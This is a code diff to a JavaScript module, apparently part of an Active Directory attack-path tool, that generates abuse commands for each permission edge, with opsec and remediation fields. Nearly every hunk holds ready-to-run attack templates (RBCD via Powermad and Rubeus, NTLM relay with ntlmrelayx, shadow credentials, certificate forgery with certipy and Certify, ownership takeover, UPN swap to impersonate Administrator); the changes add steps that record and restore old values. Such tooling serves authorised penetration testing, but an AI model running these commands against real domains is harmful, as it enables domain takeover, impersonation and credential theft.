@@ -272,13 +272,17 @@ function rbcdWindows({ tgtName, dom }) {
   const short = host.split(".")[0];
   return `# Step 1: Create attacker computer with Powermad (needs ms-DS-MachineAccountQuota > 0)\n` +
     `New-MachineAccount -MachineAccount '<evilpc>' -Password (ConvertTo-SecureString '<evil_pass>' -AsPlainText -Force)\n` +
-    `# Step 2: Allow the attacker computer to delegate to the target (RBCD)\n` +
+    `# Step 2: Note the accounts that may already delegate to the target: the next step replaces the list\n` +
+    `Get-ADComputer '${short}' -Properties PrincipalsAllowedToDelegateToAccount\n` +
+    `# Step 3: Allow the attacker computer to delegate to the target (RBCD)\n` +
     `Set-ADComputer '${short}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
-    `# Step 3: Turn its password into keys\n` +
+    `# Step 4: Turn its password into keys\n` +
     `Rubeus.exe hash /password:<evil_pass> /user:<evilpc$> /domain:${dom}\n` +
-    `# Step 4: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
+    `# Step 5: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
     `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${host} /ptt\n` +
-    `# Cleanup: clear the RBCD attribute\n` +
+    `# Cleanup: put the old list back (separate several accounts with commas)\n` +
+    `Set-ADComputer '${short}' -PrincipalsAllowedToDelegateToAccount '<old_account>'\n` +
+    `# Or clear it, if the list was empty\n` +
     `Set-ADComputer '${short}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity\n` +
     `# Cleanup: delete the temporary computer account (may need an admin)\n` +
     `Remove-ADComputer -Identity '<evilpc>' -Confirm:$false`;
@@ -353,7 +357,9 @@ function gpLinkWindows(ctx) {
     `# Link that GPO to the target\n` +
     `New-GPLink -Name '<your GPO>' -Target '${dn}'\n` +
     `# Cleanup: remove the link\n` +
-    `Remove-GPLink -Name '<your GPO>' -Target '${dn}'`;
+    `Remove-GPLink -Name '<your GPO>' -Target '${dn}'\n` +
+    `# Cleanup: delete the task from your GPO by hand (Computer Configuration, Preferences, Scheduled Tasks)\n` +
+    `gpmc.msc`;
 }
 
 // inheritLinux and inheritWindows: control of a container's DACL becomes control of what is inside.
@@ -429,6 +435,8 @@ function relayToLDAP(ctx, scheme) {
   const { tgtName, dom, dc } = ctx;
   const host = stripDomain(tgtName);
   const relay = `impacket-ntlmrelayx -t ${scheme}://${dc} -smb2support`;
+  const admin = login({ srcSam: "<admin>", dom, dc });
+  const keys = `pywhisker.py -d ${dom} -u '<admin>' -p '<pass>' --dc-ip <dc_ip> --target '${computerSam(tgtName)}'`;
   return `# Terminal 1: Start ${scheme.toUpperCase()} relay listener for RBCD\n` +
     `${relay} --delegate-access\n` +
     `# Or for shadow credentials\n` +
@@ -439,7 +447,13 @@ function relayToLDAP(ctx, scheme) {
     `impacket-getST -spn 'cifs/${host}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<new_computer$>:<new_computer_pass>'\n` +
     `# After shadow credentials: get the computer's NT hash\n` +
     `certipy auth -pfx shadow.pfx -password '<pfx_password>' -username '${computerSam(tgtName)}' -domain ${dom} -dc-ip <dc_ip>\n` +
-    computerHashLinux(ctx);
+    `${computerHashLinux(ctx)}\n` +
+    `# Cleanup after RBCD, as an admin: remove the entry and the computer account the relay created\n` +
+    `${admin} remove rbcd '${computerSam(tgtName)}' '<new_computer$>'\n` +
+    `${admin} remove object 'CN=<new_computer>,CN=Computers,${domainDN(dom)}'\n` +
+    `# Cleanup after shadow credentials, as an admin: find the key by its creation time, then remove it\n` +
+    `${keys} --action list\n` +
+    `${keys} --action remove --device-id <device_id>`;
 }
 
 // relayedCertLinux: coerce the target and use the certificate the relay got in its name.
@@ -462,17 +476,23 @@ function pkiLinux(ctx, type) {
     return read + `# Publish a template you can abuse (repeat -v for every template already there)\n` +
       `${login(ctx)} set object '${dn}' certificateTemplates -v '<template_there_now>' -v '<template>'\n` +
       `# Then enroll in it, for example as in ESC1\n` +
-      `certipy req -u '${ctx.srcSam}@${ctx.dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(ctx.tgtName)}' -template '<template>' -upn 'administrator@${ctx.dom}' -sid '<administrator_sid>'`;
+      `certipy req -u '${ctx.srcSam}@${ctx.dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(ctx.tgtName)}' -template '<template>' -upn 'administrator@${ctx.dom}' -sid '<administrator_sid>'\n` +
+      `# Cleanup: put the old list back (repeat -v for every template that was there)\n` +
+      `${login(ctx)} set object '${dn}' certificateTemplates -v '<template_there_now>'`;
   }
   if (type === "IssuancePolicy") {
     return read + `# Tie the policy to an empty universal group with rights you want; certificates with this policy then carry it (ESC13)\n` +
-      `${login(ctx)} set object '${dn}' msDS-OIDToGroupLink -v '<DN of the group>'`;
+      `${login(ctx)} set object '${dn}' msDS-OIDToGroupLink -v '<DN of the group>'\n` +
+      `# Cleanup: remove the link (add -v with the old value if there was one)\n` +
+      `${login(ctx)} set object '${dn}' msDS-OIDToGroupLink`;
   }
-  return read + `# Add your own CA certificate (logons need it here and in ${type === "RootCA" ? "NTAuthCertificates" : "Certification Authorities"} too)\n` +
+  return read + `# Add your own CA certificate (logons need it here and in ${type === "RootCA" ? "NTAuthCertificates" : "Certification Authorities"} too; repeat the first -v for every certificate already there)\n` +
     `${login(ctx)} set object '${dn}' cACertificate --raw --b64 -v '<certificate_there_now_b64>' -v '<your_ca_certificate_b64>'\n` +
     `# Then forge a certificate with your CA's key and log in\n` +
     `certipy forge -ca-pfx '<your_ca>.pfx' -upn 'administrator@${ctx.dom}' -sid '<administrator_sid>'\n` +
-    `certipy auth -pfx administrator_forged.pfx -dc-ip <dc_ip>`;
+    `certipy auth -pfx administrator_forged.pfx -dc-ip <dc_ip>\n` +
+    `# Cleanup: put the old certificates back (repeat -v for each one that was there)\n` +
+    `${login(ctx)} set object '${dn}' cACertificate --raw --b64 -v '<certificate_there_now_b64>'`;
 }
 function pkiWindows(ctx, type) {
   const dn = dnOf(ctx);
@@ -485,16 +505,20 @@ function pkiWindows(ctx, type) {
       `Set-ADObject '${dn}' -Remove @{certificateTemplates='<template>'}`;
   }
   if (type === "IssuancePolicy") {
-    return `# Tie the policy to an empty universal group with rights you want; certificates with this policy then carry it (ESC13)\n` +
+    return `# Note the link there now: the next step replaces it\n` +
+      `Get-ADObject '${dn}' -Properties msDS-OIDToGroupLink\n` +
+      `# Tie the policy to an empty universal group with rights you want; certificates with this policy then carry it (ESC13)\n` +
       `Set-ADObject '${dn}' -Replace @{'msDS-OIDToGroupLink'='<DN of the group>'}\n` +
-      `# Cleanup: remove the link\n` +
+      `# Cleanup: remove the link (or write the old value back with -Replace if there was one)\n` +
       `Set-ADObject '${dn}' -Clear msDS-OIDToGroupLink`;
   }
   return `# Add your own CA certificate (logons need it in both stores)\n` +
     `certutil -dspublish -f <your_ca>.cer ${type === "RootCA" ? "RootCA" : "NTAuthCA"}\n` +
     `# Then forge a certificate with your CA's key and log in\n` +
     `Certify.exe forge --ca-cert <your_ca_pfx> --upn administrator --sid <administrator_sid>\n` +
-    pfxLoginWindows("administrator", ctx.dom);
+    `${pfxLoginWindows("administrator", ctx.dom)}\n` +
+    `# Cleanup: pick your certificate in the list this opens, and delete it\n` +
+    `certutil -viewdelstore "ldap:///${dn}?cACertificate?base?objectClass=certificationAuthority"`;
 }
 
 const PKI_TYPES = new Set(["EnterpriseCA", "RootCA", "NTAuthStore", "IssuancePolicy"]);
@@ -600,6 +624,13 @@ function ownerLinux(ctx) {
     `impacket-owneredit -action write -new-owner '${ctx.srcSam}' ${impacketTargetFlag(ctx)} -dc-host ${ctx.dc} ${as(ctx)}`;
 }
 
+const GIVE_BACK = "give the object back to its old owner (as an admin: other accounts can only make themselves the owner)";
+const giveBackLinux = (ctx) => `${login(ctx)} set owner '${targetIdentity(ctx)}' '<original_owner>'`;
+const ownerWindows = (ctx, who) => `Set-DomainObjectOwner -Identity '${targetIdentity(ctx)}' -OwnerIdentity '${who}'`;
+// PowerView does not print the old owner when it sets a new one, so read it first.
+const readOwnerWindows = (ctx) => `# Note the owner the target has now (PowerView)\n` +
+  `Get-DomainObject -Identity '${targetIdentity(ctx)}' -SecurityMasks Owner\n`;
+
 function enrollLinux({ srcSam, tgtName, dom }) {
   return `# Request a certificate using the enrollment right\n` +
     `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '<ca_name>' -template '${stripDomain(tgtName)}'`;
@@ -623,13 +654,15 @@ function upnSwapLinux(dom, template) {
   const me = `-u '<attacker>@${dom}' -p '<pass>' -dc-ip <dc_ip>`;
   return `# Step 1: Take over the victim account and get its NT hash\n` +
     `certipy shadow auto ${me} -account '<victim>'\n` +
-    `# Step 2: Change the victim's UPN to the account you want\n` +
+    `# Step 2: Note the UPN the victim has now\n` +
+    `certipy account read ${me} -user '<victim>'\n` +
+    `# Step 3: Change the victim's UPN to the account you want\n` +
     `certipy account update ${me} -user '<victim>' -upn Administrator\n` +
-    `# Step 3: Enroll as the victim (a template that needs a mail address fails until the victim has one)\n` +
+    `# Step 4: Enroll as the victim (a template that needs a mail address fails until the victim has one)\n` +
     `certipy req -u '<victim>@${dom}' -hashes ':<victim_nt>' -dc-ip <dc_ip> -ca '<ca>' -template '${template}'\n` +
-    `# Step 4: Put the UPN back before you log in\n` +
-    `certipy account update ${me} -user '<victim>' -upn '<victim>@${dom}'\n` +
-    `# Step 5: Log in with the certificate\n` +
+    `# Step 5: Put the old UPN back before you log in (-upn '' if there was none)\n` +
+    `certipy account update ${me} -user '<victim>' -upn '<old_upn>'\n` +
+    `# Step 6: Log in with the certificate\n` +
     `certipy auth -pfx administrator.pfx -domain ${dom} -dc-ip <dc_ip>`;
 }
 function upnSwapWindows(dom, template) {
@@ -637,12 +670,14 @@ function upnSwapWindows(dom, template) {
     `Whisker.exe add /target:<victim>\n` +
     `# Step 2: Log in as the victim with the certificate and password Whisker printed\n` +
     `Rubeus.exe asktgt /user:<victim> /domain:${dom} /certificate:<victim_pfx_base64> /password:<pfx_password> /ptt\n` +
-    `# Step 3: From a shell that can write to the victim, change its UPN to the account you want\n` +
+    `# Step 3: Note the UPN the victim has now (PowerView)\n` +
+    `Get-DomainObject -Identity '<victim>' -Properties userprincipalname\n` +
+    `# Step 4: From a shell that can write to the victim, change its UPN to the account you want\n` +
     `Set-DomainObject -Identity '<victim>' -Set @{userprincipalname='Administrator'}\n` +
-    `# Step 4: Enroll as the victim\n` +
+    `# Step 5: Enroll as the victim\n` +
     `Certify.exe request --ca '<ca_fqdn>\\<ca>' --template '${template}'\n` +
-    `# Step 5: Put the UPN back before you log in\n` +
-    `Set-DomainObject -Identity '<victim>' -Set @{userprincipalname='<victim>@${dom}'}\n` +
+    `# Step 6: Put the old UPN back before you log in (-Clear userprincipalname if there was none)\n` +
+    `Set-DomainObject -Identity '<victim>' -Set @{userprincipalname='<old_upn>'}\n` +
     pfxLoginWindows("Administrator", dom) + `\n` +
     `# Cleanup: remove the shadow credential\n` +
     `Whisker.exe remove /target:<victim> /deviceid:<device_id>`;
@@ -939,13 +974,11 @@ export const EDGE_INTEL = {
     linuxAbuse: (ctx) =>
       `${ownerLinux(ctx)}\n` +
       grantLinux(ctx, "Step 2: As the owner, give yourself the rights you need",
-        `\n# Cleanup: give the object back to its old owner (as an admin: other accounts can only make themselves the owner)\n${login(ctx)} set owner '${targetIdentity(ctx)}' '<original_owner>'`),
-    windowsAbuse: (ctx) => {
-      const owner = (who) => `Set-DomainObjectOwner -Identity '${targetIdentity(ctx)}' -OwnerIdentity '${who}'`;
-      return `# Step 1: Take ownership of the target (PowerView)\n${owner(ctx.srcSam)}\n` +
-        grantWindows(ctx, "Step 2: As the owner, give yourself the rights you need",
-          `\n# Cleanup: give the object back to its old owner (as an admin: other accounts can only make themselves the owner)\n${owner("<original_owner>")}`);
-    },
+        `\n# Cleanup: ${GIVE_BACK}\n${giveBackLinux(ctx)}`),
+    windowsAbuse: (ctx) =>
+      `${readOwnerWindows(ctx)}# Step 1: Take ownership of the target (PowerView)\n${ownerWindows(ctx, ctx.srcSam)}\n` +
+      grantWindows(ctx, "Step 2: As the owner, give yourself the rights you need",
+        `\n# Cleanup: ${GIVE_BACK}\n${ownerWindows(ctx, "<original_owner>")}`),
     opsec: "Emits Event ID 5136 / 4670 when nTSecurityDescriptor Owner changes. High-severity alert on Tier-0 groups, GPOs, or templates.",
     remediation: "Restore Tier-0 owner (Domain Admins / Enterprise Admins) and remove WriteOwner ACE from non-privileged principals.",
     references: ["BloodHound CE Edge: WriteOwner"]
@@ -1300,9 +1333,11 @@ export const EDGE_INTEL = {
         pfxLoginWindows("administrator", dom) + `\n` +
         `# Or turn on ESC6 instead (takes effect after the CA service restarts)\n` +
         `Certify.exe manage-ca --ca ${ca} --esc6\n` +
-        `# Cleanup: run the officer and template commands again to undo them\n` +
+        `# Cleanup: run the officer and template commands again to undo them (only those you used)\n` +
         `Certify.exe manage-ca --ca ${ca} --officer <your_sid>\n` +
-        `Certify.exe manage-ca --ca ${ca} --template SubCA`;
+        `Certify.exe manage-ca --ca ${ca} --template SubCA\n` +
+        `# Cleanup after ESC6: run it again to turn it off, then restart the CA service\n` +
+        `Certify.exe manage-ca --ca ${ca} --esc6`;
     },
     opsec: "Triggers CA configuration change Event IDs 4890 / 4899 and high-risk officer role grants.",
     remediation: "Remove ManageCA and ManageCertificates permissions from non-Tier-0 CA Administrator groups.",
@@ -1751,10 +1786,10 @@ export const EDGE_INTEL = {
     category: "ACL Abuse",
     mitre: "T1222.001 (Take Ownership, Limited by OWNER RIGHTS)",
     summary: "Principal can take ownership of the object, but OWNER RIGHTS ACEs on it mean a new owner only gets what those ACEs grant (listed in the evidence), not full DACL control.",
-    linuxAbuse: (ctx) => `${ownerLinux(ctx)}\n# then abuse the OWNER RIGHTS grant shown in the evidence`,
+    linuxAbuse: (ctx) => `${ownerLinux(ctx)}\n# Then use the OWNER RIGHTS grant shown in the evidence. Cleanup: ${GIVE_BACK}\n${giveBackLinux(ctx)}`,
     windowsAbuse: (ctx) =>
-      `# Take ownership of the target object\n` +
-      `Set-DomainObjectOwner -Identity '${targetIdentity(ctx)}' -OwnerIdentity '${ctx.srcSam}'`,
+      `${readOwnerWindows(ctx)}# Take ownership of the target object\n${ownerWindows(ctx, ctx.srcSam)}\n` +
+      `# Then use the OWNER RIGHTS grant shown in the evidence. Cleanup: ${GIVE_BACK}\n${ownerWindows(ctx, "<original_owner>")}`,
     opsec: "Owner change logs Event ID 5136 (nTSecurityDescriptor).",
     remediation: "Remove WriteOwner from non-Tier-0 principals and narrow the OWNER RIGHTS ACE.",
     references: ["BloodHound CE Edge: WriteOwnerLimitedRights"]
